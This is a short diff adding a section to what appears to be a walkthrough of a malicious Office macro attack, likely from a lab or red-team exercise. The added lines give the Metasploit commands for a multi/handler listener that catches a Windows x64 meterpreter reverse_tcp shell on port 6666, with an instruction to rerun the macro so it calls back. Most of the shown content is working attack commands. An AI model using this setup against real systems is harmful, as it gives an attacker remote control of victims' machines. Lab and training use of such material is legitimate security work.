@@ -83,3 +83,16 @@ python3 -m http.server 8000
 ```
 
 # [Macro Code Pasted as well as Macro execution](https://drive.google.com/file/d/1dbOemErktxWIFMBdYmfwQQgIyOJY5UbM/view?usp=drive_link)
+
+Setting up Metasploit listener: 
+```
+msfconsole -q
+
+use exploit/multi/handler
+set payload windows/x64/meterpreter/reverse_tcp
+set LHOST 10.0.17.39
+set LPORT 6666
+exploit -j
+```
+
+Once this is set up run our macro again and check back
